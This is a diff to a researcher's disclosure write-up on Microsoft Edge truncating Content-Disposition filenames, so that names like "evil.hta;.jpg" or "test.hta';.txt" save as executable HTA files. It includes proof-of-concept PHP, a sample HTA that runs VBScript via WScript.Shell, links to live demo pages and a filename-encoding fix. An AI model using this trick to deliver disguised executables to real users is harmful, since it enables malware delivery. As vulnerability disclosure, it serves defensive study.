@@ -2,22 +2,23 @@ Recently I have been involved in testing different upload features in applicatio
 
 Firefox is your friend. Before I go into detail on this, I think that Firefox implemented the response headers correctly. I disagree with a browser that makes assumptions about the characters in a filename. If a developer can not encode a filename correctly for the Content-Disposition header, that is on the developer. For example, if a developer 100% intended, for whatever reason, that a " or a [SPACE] be used in the header, the browser should not change that functionality.
 
-_**At the very end of this article, check out the links and try them in different browsers.**_
+_**Check out the links and try them in different browsers.**_
 
 ## Microsoft EDGE File Extension Truncation
 Valid in version Microsoft Edge 42.17134.1.0
 
-This was not the behavoir in Microsoft Edge 40.15063.674.0
+This was not the behavior in Microsoft Edge 40.15063.674.0
 
-UPDATE - Well played Microsoft, you are fixed in Microsoft Edge 44.17763.1.0
+UPDATE - Exploit 1 is patched by Microsoft, fixed in Microsoft Edge 44.17763.1.0
 
-UPDATE - Well not played...there is a different bypass though 44.18362.1.0 (most recent version tested)
+UPDATE - Exploit 2 is a different bypass, vulnerable through 44.18362.1.0 (most recent version tested)
 
-Apparently, as you will read further in this article about some tricks for work around with FireFox and all, this one completely blew my mind. Normally with a filename is wrapped in "filename.ext", you expect the filename to be filename.ext
+Normally with a filename is wrapped in "filename.ext", you expect the filename to be filename.ext
 
-Well that is just not the case with MS EDGE as of 3/9/2019. You can insert a ; in your file name such as "filename.hta;.jpg"
+### Exploit 1
+Microsoft Edge less than version 44.17763.1.0, you can insert a ; in your file name such as "filename.hta;.jpg"
 
-You would expect the filename to be filename.hta;.jpg (at least that is how is works in other browsers), but not in MS EDGE. EDGE so nicely truncates our filename. Even though our content disposition is:
+You would expect the filename to be filename.hta;.jpg (at least that is how is works in other browsers), but not in Microsoft Edge. Microsoft Edge truncates the filename. Even though our content disposition is:
 
 ```
 Content-Disposition: attachment; filename="evil.hta;.jpg"
@@ -25,8 +26,8 @@ Content-Disposition: attachment; filename="evil.hta;.jpg"
 
 Our actual file is saved to our system as evil.hta
 
-### Give it a try:
-Open your favorite browser and see what happens when you access this url (as long as you didn't use edge, it should be a txt file. If you used Edge, hopefully you got an html file - check your version):
+#### Give it a try:
+Open your favorite browser and see what happens when you access this url (as long as you didn't use edge, it should be a txt file. If you used Microsoft Edge, hopefully you got an html file prior to version 44.17763.1.0):
 
 https://www.aswsec.com/pub-release/filetype/poc.php
 
@@ -35,7 +36,7 @@ Video of the issue in Microsoft Edge 42.17134.1.0
 https://github.com/awillard1/Pen-Test-Tools/blob/master/TestFiles/msedge.mp4
 
 Proof of concept code
-```php
+```
 <?php
 $fp = @fopen('test.txt','r');
 header('Content-Type: "text/plain"');
@@ -54,6 +55,74 @@ If the developer would have encoded the filename, this wouldn't have been an iss
 ```php
 header('Content-Disposition: attachment; filename="test.html%3b.txt"');
 ```
+
+### Exploit 2
+Microsoft has determined that a fix for this issue will be considered in a future version of this product or service.
+
+Web applications that do not properly encode the filename and users browse with MS Edge <= 44.18362.1.0 are vulnerable to downloading malicious files. Using '; in a filename bypasses the true extension and the downloaded content type.
+
+Video of the issue in Microsoft Edge 44.18362.1.0
+
+https://github.com/awillard1/Pen-Test-Tools/blob/master/TestFiles/msedge2.mp4
+
+#### Give it a try:
+Open MS Edge and visit:
+
+https://www.aswsec.com/pub-release/filetype/hta.php
+
+This will set on the response:
+```
+Content-Disposition: attachment; filename="test.hta';.txt"
+```
+
+Even with the quotes wrapping the filename it still downloads a hta file. The content type is text/plain; however, the file that is downloaded is a HTA and can be run after downloading.
+
+The Sample Code of the file demoing the Proof of Concept at https://www.aswsec.com/pub-release/filetype/hta.php:
+```
+<?php
+$fp = @fopen('test.hta.txt','r');
+$str = "test.hta';.txt";
+
+header('Content-Type: text/plain');
+header('Content-Disposition: attachment; filename="'.$str.'"');
+header("Content-Length:".filesize($fp));
+fpassthru($fp);
+fclose($fp)
+?>
+```
+
+This results in the following response:
+
+```
+HTTP/1.1 200 OK
+Content-Type: text/plain;charset=UTF-8
+Connection: close
+Date: Wed, 07 Aug 2019 17:04:58 GMT
+Server: Apache
+X-Powered-By: PHP/7.3.7
+Content-Disposition: attachment; filename="test.hta';.txt"
+Content-Length: 378
+
+<HTA:APPLICATION
+APPLICATIONNAME="aswsec"
+BORDER="dialog"
+ID="LDSupport"
+SCROLL="no"
+SINGLEINSTANCE="yes"
+CAPTION="yes"
+SYSMENU="yes"
+SHOWINTASKBAR="yes"
+contextMenu="no"
+SELECTION="no"
+icon="">
+<script language="VBScript">
+Set objShell = CreateObject("WScript.Shell")
+strUser = objShell.ExpandEnvironmentStrings("%UserName%")
+MsgBox(strUser)
+</script>
+```
+
+This would normally have the filename test.hta';.txt and be a txt. However, notice the filename of your downloaded file. The .txt is stripped from the filename allowing the malicious file type.
 
 ## Not all periods are exactly the same
 
